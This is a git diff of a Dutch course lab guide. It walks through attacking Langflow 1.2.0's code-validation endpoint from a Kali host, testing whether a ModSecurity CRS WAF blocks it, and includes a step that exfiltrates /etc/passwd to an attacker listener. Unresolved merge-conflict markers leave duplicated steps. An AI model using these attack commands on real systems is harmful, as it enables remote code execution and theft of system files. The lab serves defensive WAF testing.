@@ -100,59 +100,95 @@ Sinds de laatste herstart zijn er ook logbestanden in `exfil/` (`listener.log`, 
 
 Voer deze stappen uit in deze volgorde. Elke stap heeft een verwacht resultaat, zodat je weet of het goed ging.
 
-**Stap 1: Docker starten.** Docker Desktop moet draaien in Linux-modus.
-```powershell
+> Opstelling: **victim** = Ubuntu (`172.16.120.128`), draait de Docker-stack. **aanvaller** = Kali (`172.16.120.136`), draait de listener en stuurt de aanvallen. De aanval-curls gaan vanaf Kali naar het victim-IP op poort `8080`, met de map `~/LangflowLab` als werkmap (de payload-paden zijn relatief). Elk blok is gemarkeerd met waar je het uitvoert.
+
+**Stap 1: Docker draait. [op de victim / Ubuntu]**
+```bash
 docker info --format "{{.ServerVersion}}"
 ```
-Verwacht: een versienummer. Als dat een fout geeft, start Docker Desktop.
+Verwacht: een versienummer. Zo niet, start de Docker-service (`sudo systemctl start docker`).
 
-**Stap 2: de listener starten (aparte terminal, laat hem open staan).**
-```powershell
-cd C:\Users\yorbe\Desktop\cybersecurity-advanced-lab5\LangflowLab
-python exfil\listener.py
+**Stap 2: de listener starten (aparte terminal, laat hem open staan). [op Kali]**
+```bash
+cd ~/LangflowLab/exfil
+python3 listener.py
 ```
-Verwacht: de terminal blijft wachten. De listener luistert dan op `127.0.0.1:9000`.
+Verwacht: de terminal blijft wachten. De listener luistert op `0.0.0.0:9000` en ontvangt dus verbindingen van de victim-VM.
 
-**Stap 3: de stack starten.**
-```powershell
+**Stap 3: de stack starten. [op de victim / Ubuntu]**
+```bash
+cd ~/langflow
 docker compose up -d
 ```
 Verwacht: de containers `bunkerweb-lab` en `langflow-lab` staan op `Started`.
 
+<<<<<<< Updated upstream
 **Stap 4: wachten tot BunkerWeb klaar is.** Zolang de config genereert, geeft BunkerWeb een wachtpagina met de titel "Generating..." en HTTP 200. Dat is niet echt. Controleer daarom op de inhoud, niet alleen op de statuscode.
 ```powershell
 curl.exe -s -H "Host: lab.local" http://127.0.0.1:8081/api/v1/version
+=======
+**Stap 4: wachten tot BunkerWeb klaar is (reconnaissance). [op Kali]** Zolang de config genereert, geeft BunkerWeb een wachtpagina met de titel "Generating..." en HTTP 200. Dat is niet echt. Controleer daarom op de inhoud, niet alleen op de statuscode.
+```bash
+cd ~/LangflowLab
+curl -s -H "Host: lab.local" http://172.16.120.128:8080/api/v1/version
+>>>>>>> Stashed changes
 ```
 Verwacht: `{"version":"1.2.0","main_version":"1.2.0","package":"Langflow"}`. Als je "Generating" ziet, wacht 10 seconden en probeer opnieuw.
 
 **Stap 5: Langflow-versie vastleggen (reconnaissance).** Dat is stap 4 hierboven. Het resultaat is het bewijs voor de fase Reconnaissance.
 
+<<<<<<< Updated upstream
 **Stap 6: aanval met CRS aan (standaard).** Dit is de baseline: BunkerWeb moet blokkeren.
 ```powershell
 curl.exe -s -o NUL -w "%{http_code}" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://127.0.0.1:8081/api/v1/validate/code --data-binary "@payloads/uitvoering.json"
+=======
+**Stap 6: aanval met CRS aan (standaard). [op Kali]** Dit is de baseline: BunkerWeb moet blokkeren.
+```bash
+cd ~/LangflowLab
+curl -s -o /dev/null -w "%{http_code}\n" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://172.16.120.128:8080/api/v1/validate/code --data-binary "@payloads/uitvoering.json"
+>>>>>>> Stashed changes
 ```
-Verwacht: `403`. Controleer ook dat er geen bestand is: `docker exec langflow-lab sh -c "cat /tmp/bewijs.txt"` moet een fout geven.
+Verwacht: `403`. Controleer ook dat er geen bestand is — **[op de victim]** `docker exec langflow-lab sh -c "cat /tmp/bewijs.txt"` moet een fout geven.
 
-**Stap 7: aanval met CRS uit.** Pas in `docker-compose.yml` bij `bunkerweb` de regel `USE_MODSECURITY_CRS` aan naar `"no"`, en herstart:
-```powershell
+**Stap 7: aanval met CRS uit.** Pas op de **victim** in `docker-compose.yml` bij `bunkerweb` de regel `USE_MODSECURITY_CRS` aan naar `"no"`, en herstart. **[op de victim / Ubuntu]**
+```bash
+cd ~/langflow
 docker compose up -d bunkerweb
 ```
+<<<<<<< Updated upstream
 Wacht daarna opnieuw op de versie-response uit stap 4. Voer dan de aanval uit:
 ```powershell
 curl.exe -s -o NUL -w "%{http_code}" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://127.0.0.1:8081/api/v1/validate/code --data-binary "@payloads/uitvoering.json"
+=======
+Wacht daarna opnieuw op de versie-response uit stap 4. Voer dan de aanval uit. **[op Kali]**
+```bash
+cd ~/LangflowLab
+curl -s -o /dev/null -w "%{http_code}\n" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://172.16.120.128:8080/api/v1/validate/code --data-binary "@payloads/uitvoering.json"
+```
+Controleer het bewijs — **[op de victim]**
+```bash
+>>>>>>> Stashed changes
 docker exec langflow-lab sh -c "cat /tmp/bewijs.txt"
 ```
 Verwacht: `200` en `uid=1000(user) gid=0(root) groups=0(root)`.
 
+<<<<<<< Updated upstream
 **Stap 8: exfiltratie met CRS uit.**
 ```powershell
 curl.exe -s -o NUL -w "%{http_code}" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://127.0.0.1:8081/api/v1/validate/code --data-binary "@payloads/exfiltratie.json"
 docker exec langflow-lab sh -c "cat /tmp/dummy.txt"
 dir exfil\ontvangen
+=======
+**Stap 8: exfiltratie `/etc/passwd` met CRS uit. [op Kali]** De payload leest een bestand dat al op de server staat en stuurt het naar de listener.
+```bash
+cd ~/LangflowLab
+curl -s -o /dev/null -w "%{http_code}\n" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://172.16.120.128:8080/api/v1/validate/code --data-binary "@payloads/exfiltratie-passwd.json"
+cat exfil/ontvangen/*
+>>>>>>> Stashed changes
 ```
-Verwacht: `200`, de tekst `NEP-TESTDATA-001`, en een nieuw bestand in `exfil\ontvangen` met de inhoud `NEP-TESTDATA-001`. In de listener-terminal verschijnt een regel `ontvangen 16 bytes`.
+Verwacht: `200`, en de inhoud van `/etc/passwd` in een nieuw bestand in `exfil/ontvangen/`. In de listener-terminal verschijnt een regel `ontvangen <N> bytes van 172.16.120.128`.
 
-**Stap 9: CRS weer aan.** Zet `USE_MODSECURITY_CRS` terug naar `"yes"`, herstart `bunkerweb`, wacht op de versie-response, en herhaal stap 6 en 8. Verwacht: beide `403`.
+**Stap 9: CRS weer aan.** Zet op de **victim** `USE_MODSECURITY_CRS` terug naar `"yes"`, herstart `bunkerweb`, wacht op de versie-response, en herhaal stap 6 en 8. Verwacht: beide `403`.
 
 **Stap 10: opruimen.** Zie sectie 11.
 
